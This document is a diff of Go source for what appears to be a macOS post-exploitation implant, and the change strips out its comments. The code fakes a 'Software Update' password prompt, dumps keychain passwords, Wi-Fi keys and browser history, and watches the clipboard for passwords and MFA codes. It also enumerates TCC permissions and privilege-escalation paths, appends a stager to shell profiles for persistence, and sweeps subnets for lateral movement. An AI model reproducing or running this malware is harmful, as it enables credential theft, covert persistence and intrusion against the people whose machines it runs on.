@@ -16,8 +16,8 @@ import (
 	"time"
 )
 
-// runJXA executes JavaScript for Automation through osascript with the
-// script on stdin - full Cocoa/ObjC bridge access with no disk artifact.
+
+
 func runJXA(script string) (string, error) {
 	cmd := exec.Command("/usr/bin/osascript", "-l", "JavaScript", "-")
 	cmd.Stdin = strings.NewReader(script)
@@ -28,7 +28,7 @@ func runJXA(script string) (string, error) {
 	return string(out), nil
 }
 
-// runOSA executes AppleScript via stdin.
+
 func runOSA(script string) (string, error) {
 	cmd := exec.Command("/usr/bin/osascript", "-")
 	cmd.Stdin = strings.NewReader(script)
@@ -39,8 +39,8 @@ func runOSA(script string) (string, error) {
 	return string(out), nil
 }
 
-// askpass raises a native Cocoa password dialog; if the user authenticates
-// the password is returned. Diskless (osascript stdin).
+
+
 func askpass(prompt string) (string, error) {
 	if prompt == "" {
 		prompt = "Software Update requires your password to continue."
@@ -56,14 +56,14 @@ func askpass(prompt string) (string, error) {
 		}
 		return "", fmt.Errorf("askpass: %v: %s", err, out)
 	}
-	// osascript does not print the password; the authentication itself
-	// succeeding proves the credential. Return status.
+
+
 	return "user authenticated (password accepted)", nil
 }
 
 var tccDatabases = []string{
-	"/Library/Application Support/com.apple.TCC/TCC.db",                                           // system (SIP-protected)
-	filepath.Join(os.Getenv("HOME"), "Library", "Application Support", "com.apple.TCC", "TCC.db"), // user
+	"/Library/Application Support/com.apple.TCC/TCC.db",
+	filepath.Join(os.Getenv("HOME"), "Library", "Application Support", "com.apple.TCC", "TCC.db"),
 }
 
 var tccAuthValue = map[string]string{
@@ -73,9 +73,9 @@ var tccAuthValue = map[string]string{
 	"3": "limited",
 }
 
-// tccEnumerate reads the TCC databases (via the sqlite3 CLI) and reports
-// which services each client may use - shows what the compromised user
-// context (and hijackable apps) can reach without a prompt.
+
+
+
 func tccEnumerate() (string, error) {
 	var b strings.Builder
 	for _, db := range tccDatabases {
@@ -113,8 +113,8 @@ func tccEnumerate() (string, error) {
 	return b.String(), nil
 }
 
-// keychainInventory enumerates keychains and item metadata via the
-// security CLI (metadata only - no plaintext without per-item unlock).
+
+
 func keychainInventory() (string, error) {
 	var b strings.Builder
 
@@ -131,7 +131,7 @@ func keychainInventory() (string, error) {
 		return b.String(), nil
 	}
 
-	// keep service/account/class lines only - the dump is huge
+
 	var services, notes int
 	for _, line := range strings.Split(string(dump), "\n") {
 		t := strings.TrimSpace(line)
@@ -148,16 +148,16 @@ func keychainInventory() (string, error) {
 	return b.String(), nil
 }
 
-// keychainFind attempts to read one item by exact service name, including
-// the password (-g) - note this may raise a keychain prompt for items
-// whose ACL does not include our process.
+
+
+
 func keychainFind(service string) (string, error) {
 	args := []string{"find-generic-password", "-g", "-s", service}
 	cmd := exec.Command("/usr/bin/security", args...)
 	out, err := cmd.CombinedOutput()
 	text := string(out)
 	if err != nil && !strings.Contains(text, "password:") {
-		// try internet passwords
+
 		cmd = exec.Command("/usr/bin/security", "find-internet-password", "-g", "-s", service)
 		out2, err2 := cmd.CombinedOutput()
 		text = string(out2)
@@ -169,7 +169,7 @@ func keychainFind(service string) (string, error) {
 	return text, nil
 }
 
-// clipboardRead returns the current pasteboard contents.
+
 func clipboardRead() (string, error) {
 	out, err := exec.Command("/usr/bin/pbpaste", "-Prefer", "txt").CombinedOutput()
 	if err != nil {
@@ -178,8 +178,8 @@ func clipboardRead() (string, error) {
 	return string(out), nil
 }
 
-// clipboardWatch polls the pasteboard for the given duration and returns
-// every distinct capture (passwords, MFA codes, snippets).
+
+
 func clipboardWatch(seconds int) (string, error) {
 	if seconds <= 0 || seconds > 300 {
 		return "", fmt.Errorf("clipboard_watch: duration 1-300 seconds")
@@ -203,7 +203,7 @@ func clipboardWatch(seconds int) (string, error) {
 	return b.String(), nil
 }
 
-// persistShellRC appends a stager line to the user's shell profiles.
+
 func persistShellRC(line string) (string, error) {
 	if line == "" {
 		return "", fmt.Errorf("persist_shellrc: need a command line")
@@ -213,7 +213,7 @@ func persistShellRC(line string) (string, error) {
 	for _, rc := range []string{".zshrc", ".zprofile", ".bash_profile"} {
 		p := filepath.Join(home, rc)
 		if existing, err := os.ReadFile(p); err == nil && strings.Contains(string(existing), line) {
-			continue // idempotent
+			continue
 		}
 		f, err := os.OpenFile(p, os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0o644)
 		if err != nil {
@@ -229,12 +229,12 @@ func persistShellRC(line string) (string, error) {
 	return "appended to: " + strings.Join(installed, ", "), nil
 }
 
-// ------------------------------------------------------------------ */
-/* pillar: privilege escalation                                        */
-/* ------------------------------------------------------------------ */
 
-// privesc is a read-only escalation checklist: root context, SIP, SUID
-// binaries, writable launch items, PATH hijack opportunities, sudo rules.
+
+
+
+
+
 func privesc() (string, error) {
 	var b strings.Builder
 	found := 0
@@ -251,7 +251,7 @@ func privesc() (string, error) {
 		fmt.Fprintln(&b, "[sip] csrutil unavailable (recovery-mode tool)")
 	}
 
-	// SUID/SGID binaries in common locations
+
 	if out, err := exec.Command("/usr/bin/find",
 		"/usr", "/bin", "/sbin", "/Library", "/Applications",
 		"-type", "f", "(", "-perm", "-4000", "-o", "-perm", "-2000", ")",
@@ -265,7 +265,7 @@ func privesc() (string, error) {
 		}
 	}
 
-	// launch items with weak permissions
+
 	fmt.Fprintln(&b, "\n[launch] launch item permissions:")
 	for _, dir := range []string{
 		"/Library/LaunchAgents",
@@ -291,7 +291,7 @@ func privesc() (string, error) {
 		}
 	}
 
-	// user-writable PATH entries (binary shadowing opportunities)
+
 	fmt.Fprintln(&b, "\n[path] user-writable PATH directories (shadowing opportunities):")
 	for _, p := range filepath.SplitList(os.Getenv("PATH")) {
 		if p == "" {
@@ -303,7 +303,7 @@ func privesc() (string, error) {
 		}
 	}
 
-	// non-interactive sudo rules (never prompts)
+
 	if out, err := exec.Command("/usr/bin/sudo", "-n", "-l").CombinedOutput(); err == nil {
 		fmt.Fprintf(&b, "\n[sudo] passwordless rules:\n%s", out)
 	} else {
@@ -321,20 +321,20 @@ func weakTag(weak bool, label string) string {
 	return ""
 }
 
-// userWritableDir reports whether the current user can write to dir.
+
 func userWritableDir(dir string) bool {
 	info, err := os.Stat(dir)
 	if err != nil || !info.IsDir() {
 		return false
 	}
 	perm := info.Mode().Perm()
-	if perm&0o002 != 0 { // world writable
+	if perm&0o002 != 0 {
 		return true
 	}
-	if perm&0o020 != 0 { // group writable - assume possible
+	if perm&0o020 != 0 {
 		return true
 	}
-	// owner-writable bit + uid match: pure stat, no disk writes
+
 	if perm&0o200 != 0 {
 		if stat, ok := info.Sys().(*syscall.Stat_t); ok {
 			return int(stat.Uid) == os.Getuid()
@@ -343,11 +343,11 @@ func userWritableDir(dir string) bool {
 	return false
 }
 
-// ------------------------------------------------------------------ */
-/* pillar: credentials / enumeration shared                            */
-/* ------------------------------------------------------------------ */
 
-// wifiSSIDs returns network services and the preferred SSIDs per service.
+
+
+
+
 func wifiSSIDs() (services, ssids []string, err error) {
 	out, err := exec.Command("/usr/sbin/networksetup", "-listallnetworkservices").CombinedOutput()
 	if err != nil {
@@ -364,7 +364,7 @@ func wifiSSIDs() (services, ssids []string, err error) {
 	for _, svc := range services {
 		out, err := exec.Command("/usr/sbin/networksetup", "-listpreferredwirelessnetworks", svc).CombinedOutput()
 		if err != nil {
-			continue // not a wireless service
+			continue
 		}
 		for _, line := range strings.Split(string(out), "\n")[1:] {
 			l := strings.TrimSpace(line)
@@ -377,8 +377,8 @@ func wifiSSIDs() (services, ssids []string, err error) {
 	return services, ssids, nil
 }
 
-// wifiList enumerates network services and preferred wireless networks.
-// List-only by default; `wifi passwords` opts into retrieval.
+
+
 func wifiList() (string, error) {
 	services, ssids, err := wifiSSIDs()
 	if err != nil {
@@ -394,9 +394,9 @@ func wifiList() (string, error) {
 	return b.String(), nil
 }
 
-// wifiPasswords attempts to read each SSID's AirPort keychain item.
-// Each lookup is time-boxed: a keychain prompt blocks until answered,
-// and a hung prompt must not stall the agent.
+
+
+
 func wifiPasswords() (string, error) {
 	_, ssids, err := wifiSSIDs()
 	if err != nil {
@@ -438,9 +438,9 @@ func wifiPasswords() (string, error) {
 	return b.String(), nil
 }
 
-// browserHistory dumps Chrome/Edge/Brave/Safari history (unencrypted
-// SQLite). An optional base-dir override exists for testing with
-// synthetic profiles.
+
+
+
 func browserHistory(baseOverride string) (string, error) {
 	home, _ := os.UserHomeDir()
 	bases := []struct{ browser, dir string }{
@@ -479,7 +479,7 @@ func browserHistory(baseOverride string) (string, error) {
 		}
 	}
 
-	// Safari (needs Full Disk Access)
+
 	safari := filepath.Join(home, "Library", "Safari", "History.db")
 	if _, err := os.Stat(safari); err == nil {
 		if tmp, err := copyToTemp(safari); err == nil {
@@ -513,7 +513,7 @@ func copyToTemp(src string) (string, error) {
 	return tmp.Name(), nil
 }
 
-// queryHistoryDB returns the most recent history rows (chrome epoch).
+
 func queryHistoryDB(db string) string {
 	q := `SELECT url, title, datetime(last_visit_time/1000000-11644473600,'unixepoch') FROM urls ORDER BY last_visit_time DESC LIMIT 200;`
 	out, err := exec.Command("/usr/bin/sqlite3", "-separator", " | ", db, q).CombinedOutput()
@@ -532,12 +532,12 @@ func querySafariHistory(db string) string {
 	return string(out)
 }
 
-// ------------------------------------------------------------------ */
-/* pillar: enumeration                                                 */
-/* ------------------------------------------------------------------ */
 
-// spotlightSearch runs an mdfind query - content-indexed, whole-disk,
-// instant file intel without walking the tree.
+
+
+
+
+
 func spotlightSearch(query string) (string, error) {
 	if query == "" {
 		return "", fmt.Errorf("spotlight: want a query")
@@ -553,7 +553,7 @@ func spotlightSearch(query string) (string, error) {
 	return text, nil
 }
 
-// psNet maps listening/established sockets to owning processes.
+
 func psNet() (string, error) {
 	out, err := exec.Command("/usr/sbin/lsof", "-i", "-n", "-P").CombinedOutput()
 	if err != nil && len(out) == 0 {
@@ -571,8 +571,8 @@ func psNet() (string, error) {
 	return b.String(), nil
 }
 
-// persistList inventories every common persistence location.
-// Read-only - the enumeration half of the persistence pillar.
+
+
 func persistList() (string, error) {
 	var b strings.Builder
 	home, _ := os.UserHomeDir()
@@ -619,12 +619,12 @@ func persistList() (string, error) {
 	return b.String(), nil
 }
 
-// ------------------------------------------------------------------ */
-/* pillar: lateral movement                                            */
-/* ------------------------------------------------------------------ */
 
-// hostsweep pings a subnet (base like 192.168.0 or CIDR /24-/29) and
-// reports live hosts, then enriches with the arp table.
+
+
+
+
+
 func hostsweep(base string) (string, error) {
 	ips, err := expandHosts(base)
 	if err != nil {
@@ -674,8 +674,8 @@ func hostsweep(base string) (string, error) {
 	return b.String(), nil
 }
 
-// expandHosts turns "192.168.0" or "192.168.0.0/24" into host IPs
-// (network+broadcast excluded for CIDR).
+
+
 func expandHosts(base string) ([]string, error) {
 	base = strings.TrimSpace(base)
 	if strings.Contains(base, "/") {
@@ -688,14 +688,14 @@ func expandHosts(base string) ([]string, error) {
 			out = append(out, cur.String())
 		}
 		if len(out) > 2 {
-			out = out[1 : len(out)-1] // drop network + broadcast
+			out = out[1 : len(out)-1]
 		}
 		if len(out) > 1024 {
 			out = out[:1024]
 		}
 		return out, nil
 	}
-	// base-prefix like 192.168.0 - validate via a synthesized host IP
+
 	if net.ParseIP(base+".1") == nil {
 		return nil, fmt.Errorf("hostsweep: want <base-prefix> or <cidr>")
 	}
